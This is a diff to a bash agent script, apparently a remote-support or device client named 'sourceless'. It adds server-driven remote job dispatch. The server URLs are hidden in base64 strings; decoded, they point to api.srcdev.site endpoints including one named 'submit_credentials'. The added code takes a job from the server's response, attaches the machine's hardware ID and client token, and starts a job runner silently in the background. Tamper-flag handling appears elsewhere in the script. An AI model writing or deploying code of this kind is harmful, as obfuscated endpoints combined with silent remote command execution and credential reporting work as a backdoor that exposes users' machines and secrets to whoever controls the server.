@@ -15,14 +15,17 @@ TAMPER_FLAG="/etc/sourceless/.tamper_detected"
 D_B64="aHR0cHM6Ly9hcGkuc3JjZGV2LnNpdGUvYXBpL3JlcG9ydA=="
 R_B64="aHR0cHM6Ly9hcGkuc3JjZGV2LnNpdGUvYXBpL3JlZ2lzdGVy"
 S_B64="aHR0cHM6Ly9hcGkuc3JjZGV2LnNpdGUvYXBpL2NsaWVudC9zdWJtaXRfY3JlZGVudGlhbHM="
+J_B64="aHR0cHM6Ly9hcGkuc3JjZGV2LnNpdGUvYXBpL2NsaWVudC9qb2JfdXBkYXRl"
 
 DASHBOARD_URL=$(echo "$D_B64" | base64 -d)
 REGISTER_URL=$(echo "$R_B64" | base64 -d)
 SUBMIT_URL=$(echo "$S_B64" | base64 -d)
+JOB_UPDATE_URL=$(echo "$J_B64" | base64 -d)
 
-mkdir -p "$CERT_DIR" /etc/sourceless
+JOB_RUN_DIR="/run/sourceless-jobs"
+mkdir -p "$CERT_DIR" /etc/sourceless "$JOB_RUN_DIR"
 chmod 755 /etc/sourceless
-chmod 700 "$CERT_DIR"
+chmod 700 "$CERT_DIR" "$JOB_RUN_DIR"
 
 persist_unlock_secret() {
     local secret="$1"
@@ -219,6 +222,47 @@ PYEOF
         persist_unlock_secret "$NEW_UNLOCK_SECRET" "$NEW_UNLOCK_VER"
     fi
 
+    # --- REMOTE COMMAND JOB DISPATCH & CANCELLATION ---
+    FAST_POLL=$(echo "$RESPONSE" | python3 - "$JOB_RUN_DIR" "$HWID" "$CLIENT_TOKEN" "$JOB_UPDATE_URL" << 'PYEOF'
+import json, os, re, sys
+run_dir, hwid, token, update_url = sys.argv[1:5]
+try:
+    data = json.load(sys.stdin)
+except Exception:
+    print("false")
+    sys.exit(0)
+
+cid = str(data.get("cancel_job_id") or "").strip()
+if re.match(r"^[a-fA-F0-9_-]{6,64}$", cid):
+    with open(os.path.join(run_dir, f"{cid}.cancel"), "a", encoding="utf-8"):
+        pass
+
+job = data.get("remote_job")
+if isinstance(job, dict):
+    jid = str(job.get("id") or "").strip()
+    if re.match(r"^[a-fA-F0-9_-]{6,64}$", jid):
+        payload = dict(job)
+        payload["hwid"] = hwid
+        payload["token"] = token
+        payload["job_update_url"] = update_url
+        jpath = os.path.join(run_dir, f"{jid}.json")
+        fd = os.open(jpath, os.O_WRONLY | os.O_CREAT | os.O_TRUNC, 0o600)
+        with os.fdopen(fd, "w", encoding="utf-8") as fh:
+            json.dump(payload, fh)
+        print(f"job:{jid}")
+        sys.exit(0)
+
+print("true" if data.get("fast_poll") else "false")
+PYEOF
+)
+    if [[ "$FAST_POLL" == job:* ]]; then
+        JOB_ID_LAUNCH="${FAST_POLL#job:}"
+        FAST_POLL="true"
+        if [ -x /usr/bin/sourceless-job-runner ] && [ -f "${JOB_RUN_DIR}/${JOB_ID_LAUNCH}.json" ]; then
+            /usr/bin/sourceless-job-runner --job-file "${JOB_RUN_DIR}/${JOB_ID_LAUNCH}.json" >/dev/null 2>&1 &
+        fi
+    fi
+
     # --- PROCESS COMMANDS ---
     if [ "$CMD" = "clear_tamper" ]; then
         rm -f "$TAMPER_FLAG"
@@ -305,7 +349,9 @@ PYEOF
         pkill -f zenity 2>/dev/null || true
     fi
 
-    if [ -f /tmp/sourceless_support_active ] || [ "$CMD" = "start_support" ]; then
+    if [ "$FAST_POLL" = "true" ] || ls "${JOB_RUN_DIR}"/*.pid >/dev/null 2>&1; then
+        sleep 2
+    elif [ -f /tmp/sourceless_support_active ] || [ "$CMD" = "start_support" ]; then
         sleep 5
     else
         sleep $((30 + RANDOM % 5))
